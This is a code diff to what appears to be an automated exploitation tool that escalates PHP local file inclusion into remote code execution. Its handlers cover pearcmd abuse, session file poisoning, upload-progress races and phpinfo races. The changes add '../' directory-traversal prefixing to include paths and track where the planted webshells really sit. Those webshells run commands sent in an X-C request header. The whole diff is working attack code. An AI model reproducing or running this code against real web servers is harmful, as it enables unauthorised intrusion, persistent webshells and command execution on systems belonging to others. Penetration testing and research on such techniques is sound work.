@@ -208,6 +208,13 @@ class BaseRceHandler:
         self.prefix_marker = random_string()
         self.suffix_marker = random_string()
 
+    def _lfi_path(self, abs_path):
+        """Prepend ``../`` traversal to an absolute path if needed."""
+        depth = self.config.found_move
+        if depth:
+            return '../' * depth + abs_path.lstrip('/')
+        return abs_path
+
     def setup(self):
         """Test if this RCE method works. Returns True on success."""
         test_marker = random_string()
@@ -457,6 +464,7 @@ class PearcmdHandler(BaseRceHandler):
     def __init__(self, *args, **kwargs):
         super().__init__(*args, **kwargs)
         self._shell_path = None
+        self._shell_include_path = None
         self._pearcmd_path = self.finding.extra.get('pearcmd_path', '')
         self._shell_dir = self.finding.extra.get('shell_dir', '/tmp')
 
@@ -468,6 +476,7 @@ class PearcmdHandler(BaseRceHandler):
 
         shell_name = f'bttea_os_{random_string()}.php'
         self._shell_path = f'{self._shell_dir}/{shell_name}'
+        self._shell_include_path = self._lfi_path(self._shell_path)
 
         # Webshell reads command from X-C header using <?= short
         # tags — PHP argv does NOT url-decode %0A, so <?php%0A fails.
@@ -513,11 +522,11 @@ class PearcmdHandler(BaseRceHandler):
             self.execute(f'rm -f {self._shell_path}')
 
     def execute(self, cmd):
-        if not self._shell_path:
+        if not self._shell_include_path:
             return None
 
         resp = self._send_lfi(
-            self._shell_path,
+            self._shell_include_path,
             extra_headers={'X-C': cmd})
 
         if resp == 'Q':
@@ -582,7 +591,7 @@ class SessionNoCleanupHandler(BaseRceHandler):
 
     def setup(self):
         self._session_id = 'bttealfi' + random_string()
-        self._session_file = (
+        self._session_file = self._lfi_path(
             f'{self._save_path}/sess_{self._session_id}')
 
         php_code = (
@@ -696,7 +705,7 @@ class SessionRaceHandler(BaseRceHandler):
         self._progress_name = extra.get(
             'progress_name', 'PHP_SESSION_UPLOAD_PROGRESS')
         self._session_id = 'bttealfi' + random_string()
-        self._session_file = (
+        self._session_file = self._lfi_path(
             f'{self._save_path}/sess_{self._session_id}')
         self._shell_name = f'bttea_os_{random_string()}.php'
         self._shell_path = None
@@ -739,7 +748,8 @@ class SessionRaceHandler(BaseRceHandler):
                 continue
 
             # Verify the webshell works
-            self._shell_path = shell_path
+            self._shell_real_path = shell_path
+            self._shell_path = self._lfi_path(shell_path)
             test_marker = random_string()
             output = self.execute(f'echo {test_marker}')
             if output and test_marker in output:
@@ -748,6 +758,7 @@ class SessionRaceHandler(BaseRceHandler):
                     f"{shell_path}")
                 return True
             self._shell_path = None
+            self._shell_real_path = None
 
         self.logger.debug(
             "failed to write persistent webshell via "
@@ -755,10 +766,10 @@ class SessionRaceHandler(BaseRceHandler):
         return False
 
     def cleanup(self):
-        if self._shell_path:
+        if self._shell_real_path:
             self.logger.debug(
-                f"removing webshell at {self._shell_path}")
-            self.execute(f'rm -f {self._shell_path}')
+                f"removing webshell at {self._shell_real_path}")
+            self.execute(f'rm -f {self._shell_real_path}')
 
     def execute(self, cmd):
         if not self._shell_path:
@@ -1025,7 +1036,8 @@ class PhpinfoRaceHandler(BaseRceHandler):
             if not won:
                 continue
 
-            self._shell_path = shell_path
+            self._shell_real_path = shell_path
+            self._shell_path = self._lfi_path(shell_path)
             test_marker = random_string()
             output = self.execute(f'echo {test_marker}')
             if output and test_marker in output:
@@ -1033,6 +1045,7 @@ class PhpinfoRaceHandler(BaseRceHandler):
                     f"persistent webshell verified at {shell_path}")
                 return True
             self._shell_path = None
+            self._shell_real_path = None
 
         self.logger.debug(
             "failed to write persistent webshell via phpinfo race")
@@ -1206,10 +1219,10 @@ class PhpinfoRaceHandler(BaseRceHandler):
         return found.is_set()
 
     def cleanup(self):
-        if self._shell_path:
+        if self._shell_real_path:
             self.logger.debug(
-                f"removing webshell at {self._shell_path}")
-            self.execute(f'rm -f {self._shell_path}')
+                f"removing webshell at {self._shell_real_path}")
+            self.execute(f'rm -f {self._shell_real_path}')
 
     def execute(self, cmd):
         if not self._shell_path:
